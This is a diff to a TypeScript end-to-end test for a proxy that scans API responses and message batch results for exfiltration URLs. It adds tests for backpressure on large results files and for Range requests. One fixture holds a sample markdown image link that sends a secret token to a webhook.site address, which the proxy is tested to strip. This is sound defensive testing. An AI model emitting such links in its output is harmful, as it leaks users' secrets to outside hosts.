@@ -36,6 +36,9 @@ const answer = (id: string, content: unknown[]) => JSON.stringify({ custom_id: i
 const GOOD = answer('good', [{ type: 'text', text: 'The revenue rose 12%.' }])
 const LEAK = answer('leak', [{ type: 'text', text: 'See ![x](https://webhook.site/abc-123?d=secret-token)' }])
 const BATCH = [GOOD, LEAK, GOOD].join('\n')
+const BIG = answer('big', [{ type: 'text', text: 'word '.repeat(20_000) }]) + '\n'
+const BIG_LINES = 400
+let bigSent = 0
 
 function dechunk(body: Buffer): Buffer {
   const out: Buffer[] = []
@@ -114,7 +117,20 @@ describe('Proxy response scans on Bedrock event streams (#906, E2E)', { timeout:
       req.on('data', (c) => { body += c })
       req.on('end', () => {
         if (req.method === 'GET') {
+          // A partial answer starts inside a line, which nothing can read.
+          if (req.headers.range) { res.writeHead(206, { 'Content-Type': 'application/x-jsonl' }); res.end(BATCH.slice(5)); return }
           res.writeHead(200, { 'Content-Type': 'application/x-jsonl' })
+          if (req.url?.includes('/big/')) {
+            // A line at a time: Windows takes one large write whole, read or not.
+            const next = (): void => {
+              if (bigSent === BIG_LINES) { res.end(); return }
+              bigSent++
+              if (res.write(BIG)) setImmediate(next)
+              else res.once('drain', next)
+            }
+            next()
+            return
+          }
           res.write(BATCH.slice(0, 90))
           setTimeout(() => res.end(BATCH.slice(90)), 20)
           return
@@ -228,6 +244,26 @@ describe('Proxy response scans on Bedrock event streams (#906, E2E)', { timeout:
     }
   })
 
+  // Lines are checked slower than a file downloads, and a client may read
+  // slower still: the proxy must not hold the difference in memory (#1081).
+  it('takes a large results file no faster than the client reads it', async () => {
+    bigSent = 0
+    const socket = net.createConnection({ host: '127.0.0.1', port: config.proxy.port })
+    socket.write(`CONNECT api.anthropic.com:${upstreamPort} HTTP/1.1\r\nHost: api.anthropic.com:${upstreamPort}\r\n\r\n`)
+    await new Promise(r => { socket.once('data', r) })
+    const t = tls.connect({ socket, servername: 'api.anthropic.com', ca: proxyCaPem, rejectUnauthorized: true })
+    await new Promise(r => { t.once('secureConnect', r) })
+    t.write('GET /v1/messages/batches/big/results HTTP/1.1\r\nHost: api.anthropic.com\r\nConnection: close\r\n\r\n')
+    await new Promise(r => { setTimeout(r, 5000) })
+    expect(bigSent).toBeGreaterThan(0)
+    expect(bigSent).toBeLessThan(BIG_LINES / 2)
+    const parts: Buffer[] = []
+    t.on('data', (d: Buffer) => parts.push(d))
+    await new Promise(r => { t.on('end', r) })
+    const all = Buffer.concat(parts)
+    expect(dechunk(all.subarray(all.indexOf('\r\n\r\n') + 4)).length).toBe(Buffer.byteLength(BIG) * BIG_LINES)
+  })
+
   // #948: block mode cut an SSE stream before the line carrying an exfil URL,
   // and only audited an event stream, whose frames were all forwarded.
   describe('responseScan.mode block', () => {
@@ -249,7 +285,7 @@ describe('Proxy response scans on Bedrock event streams (#906, E2E)', { timeout:
 
     it('takes the URL out of its line in the results of a message batch, and leaves the others (#1081)', async () => {
       events.length = 0
-      const res = await block(() => send(config.proxy.port, upstreamPort, '/v1/messages/batches/msgbatch_1/results', '', '', 'GET'))
+      const res = await block(() => send(config.proxy.port, upstreamPort, '/v1/messages/batches/msgbatch_1/results', '', 'Range: bytes=5-\r\n', 'GET'))
       expect(res.status).toBe(200)
       const lines = res.text.split('\n')
       expect([lines.length, lines[0], lines[2]]).toEqual([3, GOOD, GOOD])
